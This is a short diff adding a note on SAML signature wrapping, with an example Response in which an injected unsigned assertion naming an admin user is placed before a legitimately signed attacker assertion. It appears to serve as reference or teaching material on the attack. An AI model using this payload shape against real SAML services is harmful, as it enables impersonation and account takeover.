@@ -1,0 +1,12 @@
+# SAML signature wrapping (XSW) (2025-12-09)
+
+<!-- attacker adds a second assertion; naive code reads the first -->
+<Response>
+  <Assertion ID="evil">
+     <NameID>admin@target.example</NameID>
+  </Assertion>
+  <Assertion ID="orig">
+     <NameID>attacker@evil.example</NameID>
+     <Signature>...valid...</Signature>
+  </Assertion>
+</Response>
